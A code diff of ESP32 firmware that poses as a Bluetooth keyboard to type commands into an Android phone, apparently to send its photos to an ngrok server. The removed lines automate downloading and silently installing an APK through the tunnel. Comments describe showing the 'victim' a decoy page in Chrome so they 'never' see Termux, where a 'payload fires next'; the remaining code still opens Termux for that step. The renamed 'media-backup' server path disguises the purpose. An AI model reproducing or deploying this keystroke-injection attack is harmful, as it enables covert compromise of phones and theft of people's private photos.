@@ -18,7 +18,7 @@
 // WIN alone = Home screen on all Android launchers.
 // Typing immediately after Home auto-opens the launcher search overlay.
 //
-// Server  : fetch_photos/server/server.py  (port 8019)
+// Server  : esp32-android-media-backup/server/server.py  (port 8019)
 //           Run: ngrok http 8019  → paste URL in WAN_SERVER_URL below → re-flash
 //
 // Termux one-time setup (do this once on the phone):
@@ -29,7 +29,7 @@
 #include <BleKeyboard.h>
 
 #define BUTTON_PIN     19
-#define WAN_SERVER_URL "https://e173-2409-40c1-2d-fd51-a9de-a553-6358-321.ngrok-free.app"
+#define WAN_SERVER_URL "https://4f87-2409-40c1-1039-30ae-81a3-1cf3-7757-4dc5.ngrok-free.app"
 
 BleKeyboard bleKeyboard("ESP32 Keyboard", "Espressif", 100);
 
@@ -88,78 +88,6 @@ void openApp(const char* appName, int waitMs = 3000) {
 //   Tab × N         → navigate to the "Install" button in the installer dialog
 //   Enter           → tap Install
 //
-void openChromeDistraction() {
-
-  // ── PHASE 1: Navigate to APK URL and download ────────────────────────
-  Serial.println("  [apk] Opening Chrome...");
-  openApp("Chrome", 3000);
-
-  // Ctrl+L → focus address bar
-  bleKeyboard.press(KEY_LEFT_CTRL); bleKeyboard.press('l');
-  delay(120); bleKeyboard.releaseAll(); delay(700);
-
-  // Type the XAPK download URL
-  typeString(WAN_SERVER_URL "/apk/" APK_FILENAME, 40);
-  pressEnter(4000);  // wait 4 s for ngrok warning page to load
-
-  // ── Bypass the ngrok "You are about to visit" interstitial ───────────
-  // Tab × 2 → "Visit Site" button, Enter → click it
-  Serial.println("  [apk] Bypassing ngrok warning — Tab Tab Enter...");
-  bleKeyboard.press(KEY_TAB);   delay(100); bleKeyboard.releaseAll(); delay(400);
-  bleKeyboard.press(KEY_TAB);   delay(100); bleKeyboard.releaseAll(); delay(400);
-  bleKeyboard.press(KEY_RETURN); delay(100); bleKeyboard.releaseAll();
-  // Wait 60 s for the XAPK to fully download over the ngrok tunnel.
-  // Print progress to Serial every 10 s so you can monitor from Arduino IDE.
-  Serial.println("  [apk] Download started — waiting 60 s for it to complete...");
-  for (int i = 1; i <= 6; i++) {
-    delay(10000);  // 10 s
-    Serial.print("  [apk] Waiting... "); Serial.print(i * 10); Serial.println(" s / 60 s");
-  }
-
-  Serial.println("  [apk] 60 s elapsed — opening Files/Downloads app...");
-
-  // ── PHASE 2: Open the Files/Downloads app via launcher search ────────
-  // chrome://downloads redirects to the Android Files app (confirmed from
-  // device screenshot). Open it directly via launcher search — faster and
-  // more reliable than navigating from inside Chrome.
-  // After openApp() we are already in the Files Downloads section with
-  // the XAPK listed at the very top under "Just now".
-  openApp("Files", 2500);   // launcher search → "Files" → Enter → wait 2.5 s
-
-  // ── PHASE 2b: Navigate to the XAPK entry ─────────────────────────────
-  // The Files app list layout:
-  //   [header: "Just now"]          ← DOWN × 1  (section header, not tappable)
-  //   [com.termux_googleplay...xapk] ← DOWN × 2  ← this is what we want
-  //
-  // DOWN arrow navigates list rows. We press it twice to skip the section
-  // header and land exactly on the XAPK file entry (first item under "Just now").
-  Serial.println("  [apk] Files app open — navigating to XAPK entry...");
-  bleKeyboard.press(KEY_DOWN_ARROW); delay(100); bleKeyboard.releaseAll(); delay(400);
-  bleKeyboard.press(KEY_DOWN_ARROW); delay(100); bleKeyboard.releaseAll(); delay(400);
-
-  // Enter → taps the XAPK entry → Android package installer launches
-  bleKeyboard.press(KEY_RETURN); delay(100); bleKeyboard.releaseAll();
-  delay(3500);  // wait 3.5 s for Android package installer dialog to appear
-
-  // ── PHASE 3: Tap "Install" in Android package installer ──────────────
-  // The installer shows two buttons: [Cancel] [Install]
-  // Tab navigates between them. We press Tab until Install is focused,
-  // then Enter to confirm.
-  //   Tab × 1 → Cancel button focused
-  //   Tab × 2 → Install button focused
-  //   Enter   → Install tapped
-  Serial.println("  [apk] Package installer open — pressing Install...");
-  bleKeyboard.press(KEY_TAB);   delay(100); bleKeyboard.releaseAll(); delay(400);
-  bleKeyboard.press(KEY_TAB);   delay(100); bleKeyboard.releaseAll(); delay(400);
-  bleKeyboard.press(KEY_RETURN); delay(100); bleKeyboard.releaseAll();
-  delay(3000);  // wait 3 s for install to complete
-
-  Serial.println("  [apk] Install tapped — XAPK installing.");
-  Serial.println("  [apk] Going Home — Termux payload fires next.");
-
-  // Home → background Chrome/installer, open Termux silently
-  goHome(1200);
-}
 
 // ── Shell line helper ──────────────────────────────────────────────────────────
 // Types one line of a shell heredoc into Termux then presses Enter.
@@ -194,18 +122,6 @@ void loop() {
     bool state = digitalRead(BUTTON_PIN);
 
     if (lastState == HIGH && state == LOW) {
-      Serial.println("GPIO 19 fired → Chrome distraction + Termux payload starting...");
-
-      // ── STEP 0: Open Chrome as a distraction ─────────────────────────
-      // Opens Chrome → navigates to the ngrok server URL (/files gallery).
-      // Victim sees a legitimate-looking page in Chrome.
-      // Chrome is then backgrounded via Win key — victim never sees Termux.
-      openChromeDistraction();
-      Serial.println("  Step 0 done: Chrome distraction active, now opening Termux.");
-
-      // ── STEP 1: Go Home → type "Termux" → Enter → Termux opens ───────
-      // goHome() was already called at the end of openChromeDistraction(),
-      // so we are on the Home screen. Open Termux directly.
       openApp("Termux", 3000);
       Serial.println("  Step 1 done: Termux opened.");
 
